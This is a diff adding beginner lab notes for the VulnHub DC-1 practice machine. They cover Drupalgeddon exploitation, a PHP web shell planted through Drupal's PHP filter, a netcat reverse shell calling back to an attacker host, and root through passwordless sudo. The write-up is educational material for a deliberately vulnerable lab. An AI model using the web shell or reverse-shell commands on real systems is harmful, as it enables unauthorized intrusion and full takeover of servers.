@@ -1,0 +1,94 @@
+# DC-1 Lab Notes (Simple Version)
+
+## What is DC-1?
+DC-1 is a practice hacking machine (from VulnHub). It runs an old, deliberately buggy website (Drupal 7 on Debian 7). The goal: break in, then become root (full control).
+
+
+## Our machines
+- **Kali (attacker)**: 192.168.75.128
+- **DC-1 (target)**: 192.168.75.129
+
+
+## Step 1: Get in as website admin
+
+The Drupal site had a known bug (SQL Injection, CVE-2014-3704 "Drupalgeddon"). A ready-made script used this bug to create a fake admin account (`testadmin` / `testpass`) without needing to log in first. We used that account to log into the site.
+
+## Step 2: Turn admin access into server access
+
+1. In Drupal settings, we turned on the **PHP filter** module. This lets a page run real code instead of just showing text.
+2. We made a new page with this code in it:
+
+```php
+<?php system($_GET['cmd']); ?>
+```
+
+3. We set that page's format to **PHP code** and saved it.
+4. Now visiting the page's link with `&cmd=id` made the server run the `id` command and show the result:
+
+```
+uid=33(www-data)
+
+uid=33(www-data) — what it means
+
+This is the output of the Linux id command. It tells you which user account you're currently running as on the system.
+
+uid = "User ID" — every Linux user account has a unique number attached to it internally.
+33 = the actual number assigned to this account.
+www-data = the human-readable name for that account (so 33 and www-data are literally the same user, just shown two ways).
+
+```
+
+**What this means:** `www-data` is the normal, low-power account that runs websites. We could now run commands, but only one at a time through the browser.
+
+## Step 3: Get a real, live shell (reverse shell)
+
+Running one command at a time is slow. So we made DC-1 connect back to us and give us a live terminal.
+
+1. On Kali, we waited for a connection:
+
+```bash
+nc -lvnp 4444
+```
+
+2. Through the same `cmd=` trick, we told DC-1 to call us back:
+
+```
+nc -e /bin/bash 192.168.75.128 4444
+```
+
+3. Kali showed DC-1 connecting in — success. (The Drupal browser tab looked "frozen" after this — that's normal, it's just holding the connection open.)
+4. We typed `id` directly into the Kali terminal and got `uid=33(www-data)` back — confirming a working shell.
+5. We upgraded it to a full terminal:
+
+```bash
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+## Step 4: Become root (privilege escalation)
+
+With a proper shell, we checked for ways to get more power:
+
+```bash
+sudo -l
+find / -perm -4000 -type f 2>/dev/null
+```
+
+- `sudo -l` showed `www-data` could run `sudo -s` (a root shell) **with no password**.
+- So we just ran:
+
+```bash
+sudo -s
+```
+
+and instantly became **root** (uid=0) — full control of the machine.
+
+## The full chain, in one line
+
+Website bug → fake admin login → turned on code execution → ran commands → got a live shell → found a free pass to root → became root.
+
+
+----------------> Here is only stable low level reverse shell access <-------------------
+
+
+
+
